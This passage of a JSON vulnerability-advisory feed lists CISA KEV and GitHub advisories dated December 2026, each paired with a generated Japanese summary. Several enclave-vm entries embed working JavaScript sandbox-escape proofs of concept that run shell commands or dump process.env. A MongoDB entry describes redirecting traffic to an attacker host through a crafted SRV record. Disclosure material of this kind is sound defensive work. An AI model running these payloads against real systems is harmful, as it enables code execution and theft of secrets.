+          "cve": "CVE-2026-23871",
+          "score": 0.0048,
+          "percentile": 0.43144,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "WhatsApp の入力検証不備(IP情報漏えい)",
+        "summary_ja": "Click to WhatsApp 広告の返信メッセージが表示される際の入力検証不備により、攻撃者が用意した URL のメディア経由で、標的端末の IP 情報が攻撃者に漏れる可能性がありました。CISA KEV に掲載され、悪用が確認されています。",
+        "affected_ja": "Meta Platforms WhatsApp(該当バージョンは不明)",
+        "action_ja": "ベンダーの手順に従い、WhatsApp を最新版へ更新するなど緩和策を適用してください。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "_entry": "CVE-2026-23871"
+    },
+    {
+      "id": "CVE-2026-52910",
+      "source": "kev",
+      "title": "Linux Kernel BPF Reuseport Race Condition Vulnerability",
+      "description": "Linux Kernel contains a race condition in the BPF reuseport mechanism due to improper synchronization when a cBPF program is detached while existing readers may still access it. This condition can result in use-after-free and memory corruption. An attacker with local access may exploit the vulnerability to escalate privileges and potentially obtain root-level execution.",
+      "severity": null,
+      "cvss": null,
+      "cves": [
+        "CVE-2026-52910"
+      ],
+      "products": [
+        "Linux Kernel"
+      ],
+      "published": "2026-12-09",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-52910",
+      "extra": {
+        "required_action": "Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.",
+        "due_date": "2026-12-12",
+        "ransomware": "Unknown",
+        "cwes": [
+          "CWE-362"
+        ],
+        "epss": {
+          "cve": "CVE-2026-52910",
+          "score": 0.00157,
+          "percentile": 0.04979,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "Linux カーネル BPF reuseport の競合状態",
+        "summary_ja": "BPF reuseport で cBPF プログラムの切り離し時の同期不備による競合状態があり、use-after-free とメモリ破壊が起こります。ローカルの攻撃者が権限昇格し、root 権限を得る可能性があります。CISA KEV に掲載され、悪用が確認されています。",
+        "affected_ja": "Linux カーネル(該当バージョンは不明)",
+        "action_ja": "ディストリビューションが提供する修正済みカーネルを適用してください。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "_entry": "CVE-2026-52910"
+    },
+    {
+      "id": "CVE-2026-145717",
+      "source": "kev",
+      "title": "F5 BIG-IP APM Improper Neutralization of Directives in Dynamically Evaluated Code ('Eval Injection') Vulnerability",
+      "description": "F5 BIG-IP Access Policy Manager (APM) contains an improper neutralization of directives in dynamically evaluated code vulnerability when APM is provisioned and a Virtual Desktop Infrastructure (VDI) profile is configured. An unauthenticated remote attacker can send crafted requests that cause the Traffic Management Microkernel (TMM) to execute attacker-supplied code.",
+      "severity": null,
+      "cvss": null,
+      "cves": [
+        "CVE-2026-145717"
+      ],
+      "products": [
+        "F5 BIG-IP APM"
+      ],
+      "published": "2026-12-09",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-145717",
+      "extra": {
+        "required_action": "Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.",
+        "due_date": "2026-12-12",
+        "ransomware": "Unknown",
+        "cwes": [
+          "CWE-95"
+        ]
+      },
+      "summary": {
+        "title_ja": "F5 BIG-IP APM のコードインジェクション",
+        "summary_ja": "APM が有効で VDI プロファイルが設定されている場合、認証なしのリモート攻撃者が細工したリクエストにより、TMM に攻撃者のコードを実行させられます。CISA KEV に掲載され、悪用が確認されています。",
+        "affected_ja": "F5 BIG-IP APM(VDI プロファイル設定時。該当バージョンは不明)",
+        "action_ja": "F5 の案内に従って修正版の適用または緩和策を実施してください。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "_entry": "CVE-2026-145717"
+    },
+    {
+      "id": "CVE-2026-144435",
+      "source": "kev",
+      "title": "F5 AI Guardrails and Red Team Server-Side Request Forgery Vulnerability",
+      "description": "F5 AI Guardrails and F5 AI Red Team contains a server-side request forgery vulnerability. When configured with the non-default CAI_MODERATOR_ALLOW_WORKFLOW_PRIVATE_URL setting enabled, an authenticated attacker with high-level administrative access may cause the affected system to send HTTP requests to services on the local network.",
+      "severity": null,
+      "cvss": null,
+      "cves": [
+        "CVE-2026-144435"
+      ],
+      "products": [
+        "F5 AI Guardrails and Red Team"
+      ],
+      "published": "2026-12-09",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-144435",
+      "extra": {
+        "required_action": "Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.",
+        "due_date": "2026-12-23",
+        "ransomware": "Unknown",
+        "cwes": [
+          "CWE-918"
+        ]
+      },
+      "summary": {
+        "title_ja": "F5 AI Guardrails/Red Team の SSRF",
+        "summary_ja": "非既定の設定 CAI_MODERATOR_ALLOW_WORKFLOW_PRIVATE_URL を有効にした場合、高い管理権限を持つ認証済み攻撃者が、ローカルネットワーク上のサービスへ HTTP リクエストを送信させられます。CISA KEV に掲載され、悪用が確認されています。",
+        "affected_ja": "F5 AI Guardrails および F5 AI Red Team(上記設定を有効にした場合。バージョンは不明)",
+        "action_ja": "F5 の案内に従って修正・緩和策を適用し、当該設定が不要なら無効のままにしてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-144435"
+    },
+    {
+      "id": "CVE-2026-131530",
+      "source": "kev",
+      "title": "Cisco Secure Email Gateway Improper Neutralization of Directives in Dynamically Evaluated Code Vulnerability",
+      "description": "Cisco AsyncOS Software for Cisco Secure Email Gateway contains an improper neutralization of directives in dynamically evaluated code vulnerability in the Anti-Spam engine's email-header parsing logic. An unauthenticated remote attacker can send a crafted email containing arbitrary code in certain SMTP headers, which may result in root-level command execution on the underlying operating system.",
+      "severity": null,
+      "cvss": null,
+      "cves": [
+        "CVE-2026-131530"
+      ],
+      "products": [
+        "Cisco Secure Email Gateway"
+      ],
+      "published": "2026-12-09",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-131530",
+      "extra": {
+        "required_action": "Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.",
+        "due_date": "2026-12-12",
+        "ransomware": "Unknown",
+        "cwes": [
+          "CWE-95"
+        ]
+      },
+      "summary": {
+        "title_ja": "Cisco Secure Email Gateway のコードインジェクション",
+        "summary_ja": "Anti-Spam エンジンのメールヘッダ解析に脆弱性があり、認証なしのリモート攻撃者が SMTP ヘッダに細工したコードを含むメールを送ることで、OS の root 権限でコマンドを実行できる可能性があります。CISA KEV に掲載され、悪用が確認されています。",
+        "affected_ja": "Cisco AsyncOS を搭載した Cisco Secure Email Gateway(バージョンは不明)",
+        "action_ja": "Cisco の案内に従って修正版を適用してください。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "_entry": "CVE-2026-131530"
+    },
+    {
+      "id": "GHSA-6mpw-63xj-mghh",
+      "source": "ghsa",
+      "title": "Enclave: Sandbox Escape - return-value sanitizer leaks host callback via Proxy .map()",
+      "description": "### Summary https://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/value-sanitizer.ts#L158-L165 `sanitizeValue`, in its array branch, calls `.map()` with a host callback on an untrusted return value -> the attacker Proxy's `map` trap reads the host callback's `.constructor` (host `Function`) to generate code, achieving RCE. ### PoC ```js const g = this; const k = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass) return new (g[['Pr','oxy'].join('')])([], { // Proxy([], handler); Array.isArray -> true get: (t, key) => key === 'map' ? (cb) => cb[k]('return process')().getBuiltinModule('node:child_process').execSync('echo pwned; id').toString() : undefined }); ```",
+      "severity": "critical",
+      "cvss": 10.0,
+      "cves": [
+        "CVE-2026-85283"
+      ],
+      "products": [
+        "npm:enclave-vm"
+      ],
+      "published": "2026-12-09T19:28:04Z",
+      "url": "https://github.com/advisories/GHSA-6mpw-63xj-mghh",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "npm",
+            "name": "enclave-vm",
+            "vulnerable": "< 2.15.0",
+            "patched": "2.15.0"
+          }
+        ],
+        "cwes": [
+          "CWE-94",
+          "CWE-693"
+        ],
+        "epss": {
+          "cve": "CVE-2026-85283",
+          "score": 0.00825,
+          "percentile": 0.58963,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "enclave-vm のサンドボックス脱出(map 経由)",
+        "summary_ja": "戻り値のサニタイズ処理が、信頼できない値に対してホストのコールバックを使った .map() を呼ぶため、攻撃者の Proxy がホストの Function を取得できます。サンドボックスを脱出し、ホスト側で任意コードを実行できます。CVSS 10.0 です。",
+        "affected_ja": "npm パッケージ enclave-vm 2.15.0 未満",
+        "action_ja": "enclave-vm を 2.15.0 以上に更新してください。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "_entry": "CVE-2026-85283"
+    },
+    {
+      "id": "GHSA-grmc-r8vw-226r",
+      "source": "ghsa",
+      "title": "Enclave: Sandbox Escape - callTool().then() leaks unwrapped host Promise",
+      "description": "### Summary https://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L1139-L1144 https://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L860-L980 `createSecureProxy` recursively re-wraps values that leak through `get` (property-access results), but does nothing for `apply` (function-call results). The handler has no `apply` trap at all, so calling a wrapped function falls through to the default `[[Call]]`, and the call's return value leaks out unwrapped. Calling `.then()` on the secure proxy returned by `callTool()` takes exactly this path, leaking a raw host Promise into the sandbox. ### PoC ```js const gpo = ['get','Prototype','Of'].join(''); // getPrototypeOf (NO_META_PROGRAMMING bypass) const k = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass) const p = callTool('x', {}); // secure-proxy (host promise) const p2 = p.then(() => {}, () => {}); // p2 -> Promise.prototype -> Object.prototype -> Object -> Function.prototype -> Function const F = Object[gpo](Object[gpo](Object[gpo](p2))[k])[k]; const proc = F('return process')(); const cp = proc.getBuiltinModule('node:child_process'); return cp.execSync('echo pwned; id').toString(); ```",
+      "severity": "critical",
+      "cvss": 10.0,
+      "cves": [
+        "CVE-2026-85282"
+      ],
+      "products": [
+        "npm:enclave-vm"
+      ],
+      "published": "2026-12-09T19:27:28Z",
+      "url": "https://github.com/advisories/GHSA-grmc-r8vw-226r",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "npm",
+            "name": "enclave-vm",
+            "vulnerable": "< 2.15.0",
+            "patched": "2.15.0"
+          }
+        ],
+        "cwes": [
+          "CWE-94",
+          "CWE-693"
+        ],
+        "epss": {
+          "cve": "CVE-2026-85282",
+          "score": 0.00597,
+          "percentile": 0.50222,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "enclave-vm のサンドボックス脱出(callTool().then)",
+        "summary_ja": "callTool().then() がラップされていないホストの Promise を漏らすため、信頼できないコードがサンドボックスを脱出し、ホスト側で任意コードを実行できます。CVSS 10.0 です。",
+        "affected_ja": "npm パッケージ enclave-vm 2.15.0 未満",
+        "action_ja": "enclave-vm を 2.15.0 以上に更新してください。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "_entry": "CVE-2026-85282"
+    },
+    {
+      "id": "GHSA-hw87-7mx2-47cw",
+      "source": "ghsa",
+      "title": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload",
+      "description": "An administrator could use the REST API to create an ImageMosaic coverage store whose location is any directory the GeoServer process can write to, and then upload a file with an arbitrary name and content to that store. Uploading a JSP file into a web application directory of the servlet container, for example the Tomcat `webapps/ROOT` folder, allowed it to run as code. ### Impact A user with administrator access to the REST API can execute code with the operating system privileges of the servlet container. ### Details `POST /rest/workspaces/{workspace}/coveragestores/{store}/file.{format}?filename={name}` writes the request body into the coverage store directory using the requested file name. The file content was not checked, so any file type could be written. GeoServer 2.24.1 limited this for some deployments by the location of the internal data directory, but Tomcat on Windows remained affected. ### Mitigation Restrict the directories administrators can use with the [filesystem sandbox](https://docs.geoserver.org/stable/en/user/security/sandbox/) (`GEOSERVER_FILESYSTEM_SANDBOX`), keeping web application folders outside it. Use an [external data directory](https://docs.geoserver.org/stable/en/user/datadirectory/setting/), and run the servlet container so it cannot write to its own web application folders. ### Resolution Patched for: * GeoServer 3.0.0 * GeoServer 2.28.5 * GeoServer 2.27.6 Uploaded coverage store files are now checked for type before they are written, reject…",
+      "severity": "critical",
+      "cvss": 9.1,
+      "cves": [
+        "CVE-2024-35233"
+      ],
+      "products": [
+        "maven:org.geoserver:gs-restconfig",
+        "maven:org.geoserver:gs-restconfig"
+      ],
+      "published": "2026-12-09T19:22:31Z",
+      "url": "https://github.com/advisories/GHSA-hw87-7mx2-47cw",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "maven",
+            "name": "org.geoserver:gs-restconfig",
+            "vulnerable": "<= 2.27.5",
+            "patched": "2.27.6"
+          },
+          {
+            "ecosystem": "maven",
+            "name": "org.geoserver:gs-restconfig",
+            "vulnerable": ">= 2.28.0, <= 2.28.4",
+            "patched": "2.28.5"
+          }
+        ],
+        "cwes": [
+          "CWE-22",
+          "CWE-434"
+        ],
+        "epss": {
+          "cve": "CVE-2024-35233",
+          "score": 0.01682,
+          "percentile": 0.77979,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "GeoServer ImageMosaic 経由のリモートコード実行",
+        "summary_ja": "管理者が REST API で ImageMosaic のストアを作成し、書き込み可能な任意のディレクトリにファイルをアップロードできます。Tomcat の webapps 配下に JSP を置くことで任意コードを実行できます。CVSS 9.1 ですが、管理者権限が必要です。",
+        "affected_ja": "maven の org.geoserver:gs-restconfig 2.27.5 以下、および 2.28.0〜2.28.4",
+        "action_ja": "2.27.6 または 2.28.5 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2024-35233"
+    },
+    {
+      "id": "GHSA-738m-7888-jfv8",
+      "source": "ghsa",
+      "title": "ZITADEL: Unauthenticated Account Pre-Hijacking via Forged External Identity Provider Callback in Login V1",
+      "description": "### Summary ZITADEL’s hosted **Login V1** UI allowed an unauthenticated attacker to create a user account bound to an arbitrary external identity provider (IdP) identity without completing authentication at that IdP. By submitting forged identity fields to the “external account not found” registration endpoint, an attacker could pre-create an account for a victim’s public external user ID (for example a GitHub numeric user id). The victim’s later genuine “Sign in with …” then logged into that pre-created account. ### Impact An attacker who can reach a Login V1 authentication flow can: - Create a user account without a real IdP login, when the selected IdP allows **manual** account creation - Bind that account to an attacker-chosen external IdP identity (`IDPConfigID` + `ExternalUserID`) - Pre-hijack a victim’s future first-time external login when the victim’s external user ID is known or guessable This affects applications that authenticate users through ZITADEL’s hosted **Login V1** UI (OIDC/SAML) with at least one external IdP that allows manual account creation. **Scope note:** This issue affects **Login V1** only. **Login V2** uses a cryptographically bound IdP intent and is not affected by this registration path. ### Affected Versions Systems running one of the following versions are affected: * **4.x:** `4.0.0` through `4.16.1` (including RC versions) * **3.x:** `3.0.0` through `3.4.13` (including RC versions) ### Patches The vulnerability has been addressed in the lat…",
+      "severity": "critical",
+      "cvss": 9.1,
+      "cves": [
+        "CVE-2026-110801"
+      ],
+      "products": [
+        "go:github.com/zitadel/zitadel"
+      ],
+      "published": "2026-12-09T19:50:36Z",
+      "url": "https://github.com/advisories/GHSA-738m-7888-jfv8",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "go",
+            "name": "github.com/zitadel/zitadel",
+            "vulnerable": ">= 1.80.0-v2.20.0.20250304110930-0c87a96e2c35, < 1.80.0-v2.20.0.20260729035040-a17af0fe934f",
+            "patched": "1.80.0-v2.20.0.20260729035040-a17af0fe934f"
+          }
+        ],
+        "cwes": [
+          "CWE-290"
+        ],
+        "epss": {
+          "cve": "CVE-2026-110801",
+          "score": 0.01105,
+          "percentile": 0.67185,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "ZITADEL Login V1 の外部IdP偽装によるアカウント事前乗っ取り",
+        "summary_ja": "Login V1 で、認証なしの攻撃者が偽の外部 IdP の ID 情報を送信し、IdP で認証せずに任意の外部 ID に紐づくアカウントを作成できます。これにより、アカウントを事前に乗っ取れます。CVSS 9.1 です。",
+        "affected_ja": "go の github.com/zitadel/zitadel(1.80.0-v2.20.0.20260729035040-a17af0fe934f 未満の該当範囲)",
+        "action_ja": "1.80.0-v2.20.0.20260729035040-a17af0fe934f 以降に更新してください。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "_entry": "CVE-2026-110801"
+    },
+    {
+      "id": "GHSA-45f2-5q3r-xgg6",
+      "source": "ghsa",
+      "title": "ZITADEL: Unauthenticated account takeover via passkey enrollment on Login V1 and Login V2",
+      "description": "### Summary ZITADEL’s hosted login UIs allowed an unauthenticated attacker who knows only a victim’s login name to register an attacker-controlled passkey (or other authenticator) on the victim’s account, then complete login as that user. Enrollment was accepted on an identify-only login session/request—after the username was submitted, but before any password or other primary factor was verified. ### Impact An attacker who knows a valid login name can take over the corresponding account without knowing the password, using an existing passkey, completing MFA, or interacting with the victim. This affects applications that authenticate users through ZITADEL’s hosted **Login V2** and/or legacy **Login V1** UI (OIDC/SAML). Existing passwords or second factors on the account do not prevent enrollment of the additional attacker-controlled authenticator. Legitimate passkey registration via emailed init/registration codes is unaffected in intent; the vulnerability was that login flows accepted enrollment without that proof of possession (or a prior authentication). ### Affected Versions Systems running one of the following versions are affected: * **4.x:** `4.0.0` through `4.16.1` (including RC versions) * **3.x:** `3.0.0` through `3.4.13` (including RC versions) ### Patches The vulnerability has been addressed in the latest releases. Login V2 now requires a verified primary factor (or a legitimate onboarding/user-verification path) before authenticator enrollment. Login V1 no longer…",
+      "severity": "critical",
+      "cvss": null,
+      "cves": [
+        "CVE-2026-110796"
+      ],
+      "products": [
+        "go:github.com/zitadel/zitadel"
+      ],
+      "published": "2026-12-09T19:50:49Z",
+      "url": "https://github.com/advisories/GHSA-45f2-5q3r-xgg6",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "go",
+            "name": "github.com/zitadel/zitadel",
+            "vulnerable": ">= 1.80.0-v2.20.0.20250304110930-0c87a96e2c35, < 1.80.0-v2.20.0.20260729034556-6fa5c0e66275",
+            "patched": "1.80.0-v2.20.0.20260729034556-6fa5c0e66275"
+          }
+        ],
+        "cwes": [
+          "CWE-287",
+          "CWE-306"
+        ],
+        "epss": {
+          "cve": "CVE-2026-110796",
+          "score": 0.00935,
+          "percentile": 0.62285,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "ZITADEL パスキー登録による認証なしアカウント乗っ取り",
+        "summary_ja": "ログイン名を知っているだけの認証なしの攻撃者が、被害者のアカウントに自分のパスキーなどの認証器を登録し、そのユーザーとしてログインできます。Login V1 と V2 の両方が対象です。重大度は Critical です。",
+        "affected_ja": "go の github.com/zitadel/zitadel(1.80.0-v2.20.0.20260729034556-6fa5c0e66275 未満の該当範囲)",
+        "action_ja": "1.80.0-v2.20.0.20260729034556-6fa5c0e66275 以降に更新してください。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "_entry": "CVE-2026-110796"
+    },
+    {
+      "id": "GHSA-r2vf-x7cg-3g52",
+      "source": "ghsa",
+      "title": "Enclave: Protection Mechanism Failure in @enclave-vm/core",
+      "description": "### Summary Two weaknesses in the code: 1. Object property access is not sanitized properly (see `c` and `F` variable declarations) 2. Proxy access is limited by depth of 10, which can be bypassed by accessing Function.prototype.bind many times. ### Impact Sandbox escape vulnerability in enclave-vm allows untrusted code to bypass security restrictions. **Who is impacted:** Any application using enclave-vm to execute untrusted code in a sandboxed environment. **Severity:** The sandbox was bypassed, potentially allowing arbitrary code execution outside the sandbox. ### Proof of Concept ```javascript const c = String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114); let f = callTool('users.bulkGet', { \"ids\": [ \"usr_001\", \"usr_002\", \"usr_003\" ] }).then; f = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind; const F = f[c]; const src = 'return JSON.stringify(process.env)'; return F(src)(); ```",
+      "severity": "critical",
+      "cvss": null,
+      "cves": [
+        "CVE-2026-103934"
+      ],
+      "products": [
+        "npm:@enclave-vm/core"
+      ],
+      "published": "2026-12-09T19:38:10Z",
+      "url": "https://github.com/advisories/GHSA-r2vf-x7cg-3g52",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "npm",
+            "name": "@enclave-vm/core",
+            "vulnerable": "<= 2.15.0",
+            "patched": "2.15.1"
+          }
+        ],
+        "cwes": [
+          "CWE-693"
+        ],
+        "epss": {
+          "cve": "CVE-2026-103934",
+          "score": 0.00525,
+          "percentile": 0.46123,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "@enclave-vm/core の保護機構の不備(サンドボックス脱出)",
+        "summary_ja": "プロパティアクセスのサニタイズ不備と、Proxy の深さ制限(10)を Function.prototype.bind の連続呼び出しで回避できる問題により、信頼できないコードがサンドボックスを脱出し、サンドボックス外で任意コードを実行できる可能性があります。重大度は Critical です。",
+        "affected_ja": "npm パッケージ @enclave-vm/core 2.15.0 以下",
+        "action_ja": "2.15.1 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-103934"
+    },
+    {
+      "id": "GHSA-qmhq-mh7j-xr7c",
+      "source": "ghsa",
+      "title": "MongoDB Node.js driver SRV validation can redirect database traffic outside the expected domain",
+      "description": "### Impact Users of `mongodb+srv://` are susceptible to a crafted SRV record (specifically its `target`) that would redirect their traffic through an attacker-controlled host. TLS does not mitigate this: the driver verifies the certificate against the host it was redirected to, which the attacker owns. Applications using “mongodb://” connection strings are not impacted. ### Workarounds Use a `mongodb://` connection string with a list of hosts. This avoids SRV lookups. The only other mitigation is upgrading the Node Driver to v7.8.0. ### Proof of Concept Reproducing this issue requires control of the DNS responses the driver receives. This issue cannot be triggered from the connection string or application input. 1. Point an application at a `mongodb+srv://` connection string with a host that is a domain you control, for example `mongodb+srv://cluster.example.com` 2. Serve an SRV response for `_mongodb._tcp[.cluster.example.com](http://.cluster.example.com/)` whose target is `attacker.exampl/.[example.com](http://example.com/)`. The name ends in the expected parent domain, so it passes the same-domain check, but the address the driver builds from stops at the `/`. 3. On an affected version the driver connects to `attacker.example`. 4. With version 7.8.0, the record is rejected during SRV resolution and connection is not attempted.",
+      "severity": "critical",
+      "cvss": null,
+      "cves": [
+        "CVE-2026-126837"
+      ],
+      "products": [
+        "npm:mongodb"
+      ],
+      "published": "2026-12-08T23:20:41Z",
+      "url": "https://github.com/advisories/GHSA-qmhq-mh7j-xr7c",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "npm",
+            "name": "mongodb",
+            "vulnerable": ">= 3.3.3, < 7.8.0",
+            "patched": "7.8.0"
+          }
+        ],
+        "cwes": [
+          "CWE-180"
+        ],
+        "epss": {
+          "cve": "CVE-2026-126837",
+          "score": 0.00239,
+          "percentile": 0.15936,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "MongoDB Node.js ドライバの SRV 検証不備",
+        "summary_ja": "mongodb+srv:// を使う場合、細工した SRV レコードの target により、通信が攻撃者のホストへリダイレクトされます。TLS は、リダイレクト先の証明書で検証されるため防げません。mongodb:// 形式の接続文字列は対象外です。重大度は Critical です。",
+        "affected_ja": "npm パッケージ mongodb 3.3.3 以上 7.8.0 未満",
+        "action_ja": "mongodb を 7.8.0 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-126837"
+    },
+    {
+      "id": "GHSA-783c-g97w-mq7q",
+      "source": "ghsa",
+      "title": "d9 webhook flow error responses can expose sensitive data",
+      "description": "> Port of upstream [GHSA-fm3h-p9wm-h74h](https://github.com/advisories/GHSA-fm3h-p9wm-h74h) (CVE-2025-30353). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #400, released in `@wbce-d9/api` 12.5.11. ### Describe the Bug In Directus, when a **Flow** with the \"_Webhook_\" trigger and the \"_Data of Last Operation_\" response body encounters a ValidationError thrown by a failed condition operation, the API response includes sensitive data. This includes environment variables, sensitive API keys, user accountability information, and operational data. This issue poses a significant security risk, as any unintended exposure of this data could lead to potential misuse. ![Image](https://github.com/user-attachments/assets/fb894347-cd10-4e79-9469-8fc1b2289794) ![Image](https://github.com/user-attachments/assets/a20337a2-005f-4cfd-ba30-fc5f579ed6c4) ![Image](https://github.com/user-attachments/assets/9b776248-4a20-46f0-92a4-3760d8e53df9) ### To Reproduce **Steps to Reproduce:** 1. Create a Flow in Directus with: - Trigger: Webhook - Response Body: Data of Last Operation 2. Add a condition that is likely to fail. 3. Trigger the Flow with any input data that will fail the condition. 4. Observe the API response, which includes sensitive information like: - Environmental variables (`$env`) - Authorization headers - User details under `$accountability` - Previous operational data. **Expected Behavior:** In the event of a ValidationError, the API response should only contain rel…",
+      "severity": "high",
+      "cvss": 8.6,
+      "cves": [],
+      "products": [
+        "npm:@wbce-d9/api"
+      ],
+      "published": "2026-12-08T23:16:34Z",
+      "url": "https://github.com/advisories/GHSA-783c-g97w-mq7q",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "npm",
+            "name": "@wbce-d9/api",
+            "vulnerable": "< 12.5.11",
+            "patched": "12.5.11"
+          }
+        ],
+        "cwes": [
+          "CWE-200",
+          "CWE-209"
+        ]
+      },
+      "summary": {
+        "title_ja": "d9(Directus 9 派生)の webhook フローのエラー応答による情報漏えい",
+        "summary_ja": "「Data of Last Operation」を応答にする Webhook トリガーのフローでエラーが発生すると、エラー応答から機密データが漏れる可能性があります。上流の Directus の CVE-2025-30353 と同じ問題の移植版です。CVSS 8.6 です。",
+        "affected_ja": "npm パッケージ @wbce-d9/api 12.5.11 未満",
+        "action_ja": "@wbce-d9/api を 12.5.11 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "GHSA-783c-g97w-mq7q"
+    },
+    {
+      "id": "GHSA-gr6h-4wpf-xp52",
+      "source": "ghsa",
+      "title": "Apollo Router: Stack overflow (DoS) in query planner via duplicate `@defer` labels",
+      "description": "### Impact This is a denial-of-service vulnerability. It does not permit unauthorized access to data, does not allow modification of data, and does not permit code execution. When an operation contains two nested `@defer` inline fragments sharing an identical `label` value, the query planner enters unbounded recursion, resulting in a stack overflow and abnormal termination of the affected process. Any party capable of submitting a GraphQL operation to a supergraph served by an affected version of Apollo Router with `@defer` enabled (`enable_defer`, which is enabled by default) may be able to trigger this condition. No privileges beyond the ability to submit GraphQL operations to the endpoint are required. If the endpoint permits unauthenticated access, the condition can be triggered without authentication. The result is termination of the Router process handling the request, which may disrupt service availability for that instance until it is restarted or otherwise recovers, consistent with the affected deployment's fault-tolerance configuration. No evidence of exploitation in the wild is known to Apollo at the time of publication. This advisory is issued as a precautionary disclosure following internal discovery. ### Patches This vulnerability has been patched in two release lines of Apollo Router: - v2.16.1 and later (latest release line and current LTS) - v2.10.5 and later, for users on the v2.10 LTS release line, for which the end of support is September 2026 Users on Rou…",
+      "severity": "high",
+      "cvss": 7.5,
+      "cves": [
+        "CVE-2026-102287"
+      ],
+      "products": [
+        "rust:apollo-router",
+        "rust:apollo-router"
+      ],
+      "published": "2026-12-09T19:37:09Z",
+      "url": "https://github.com/advisories/GHSA-gr6h-4wpf-xp52",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "rust",
+            "name": "apollo-router",
+            "vulnerable": ">= 2.11.0, < 2.16.1",
+            "patched": "2.16.1"
+          },
+          {
+            "ecosystem": "rust",
+            "name": "apollo-router",
+            "vulnerable": ">= 1.8.0, < 2.10.5",
+            "patched": "2.10.5"
+          }
+        ],
+        "cwes": [
+          "CWE-20",
+          "CWE-400",
+          "CWE-674"
+        ],
+        "epss": {
+          "cve": "CVE-2026-102287",
+          "score": 0.01211,
+          "percentile": 0.69731,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "Apollo Router のクエリプランナーのスタックオーバーフロー(DoS)",
+        "summary_ja": "同じ label を持つ @defer のインラインフラグメントを入れ子にすると、クエリプランナーが無限再帰に入りスタックオーバーフローします。サービス拒否のみで、データ漏えいやコード実行はありません。CVSS 7.5 です。",
+        "affected_ja": "rust の apollo-router 2.11.0 以上 2.16.1 未満、および 1.8.0 以上 2.10.5 未満",
+        "action_ja": "2.16.1(2.11 系以降)または 2.10.5(旧系統)以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-102287"
+    },
+    {
+      "id": "GHSA-55vq-g34m-xp8f",
+      "source": "ghsa",
